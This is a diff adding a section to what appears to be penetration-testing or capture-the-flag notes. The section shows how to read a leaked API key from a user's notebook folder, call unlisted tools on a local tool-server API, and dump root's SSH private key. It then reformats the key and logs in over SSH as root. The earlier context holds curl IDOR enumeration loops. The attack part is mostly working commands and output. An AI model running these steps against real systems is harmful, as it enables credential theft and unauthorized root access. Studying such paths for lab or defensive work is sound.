@@ -121,6 +121,8 @@ curl -s -w "\n" -X 'GET' \
 done
 ```
 
+---
+
 ### ffuf IDOR Enumeration
 
 ```bash
@@ -617,4 +619,57 @@ curl -s -w "\n" -X 'GET' \
   -H 'accept: application/json' \
   -H 'Authorization: Bearer JWT_TOKEN' | jq
 done
+```
+
+---
+
+## Callable tools hidden from an API listing
+
+Inspect the local service process and application source when a loopback API requires a key. In the observed path, a Jupyter user's notebook directory contained `.opsmcp_key`; the API accepted its value in `X-API-Key`. `GET /` advertised `/tools/list`, `/tools/call`, and `/health`.
+
+```bash
+cat /home/USER/notebooks/.opsmcp_key
+curl http://127.0.0.1:5000/
+curl -H 'X-API-Key: API_KEY' http://127.0.0.1:5000/tools/list
+```
+
+The source separated visible and hidden tool names but checked calls against their union:
+
+```python
+ALL_TOOLS = {**VISIBLE_TOOLS, **HIDDEN_TOOLS}
+# /tools/list returns VISIBLE_TOOLS only
+# /tools/call checks tool_name in ALL_TOOLS
+```
+
+The visible list contained four operations tools. The unlisted `ops._debug_mode` call returned the hidden tool names, including `ops._admin_dump`:
+
+```bash
+curl -H 'X-API-Key: API_KEY' -H 'Content-Type: application/json' \
+  -d '{"name":"ops._debug_mode"}' http://127.0.0.1:5000/tools/call
+```
+
+```json
+{"debug":true,"hidden_tools":["ops._admin_dump","ops._debug_mode"]}
+```
+
+The source showed that `ops._admin_dump` accepted `target` and `confirm`. The observed `ssh_keys` request returned a root private key because the API process ran as root:
+
+```bash
+curl -H 'X-API-Key: API_KEY' -H 'Content-Type: application/json' \
+  -d '{"name":"ops._admin_dump","arguments":{"target":"ssh_keys","confirm":true}}' \
+  http://127.0.0.1:5000/tools/call
+```
+
+```json
+{"target":"ssh_keys","root_private_key":"-----BEGIN OPENSSH PRIVATE KEY-----\n..."}
+```
+
+Reconstruct the key with its PEM line breaks before using it. The observed workflow replaced literal `\n` in Vim and authenticated over SSH as root:
+
+```text
+:%s/\\n/\r/g
+```
+
+```bash
+ssh root@TARGET -i id_rsa
 ```
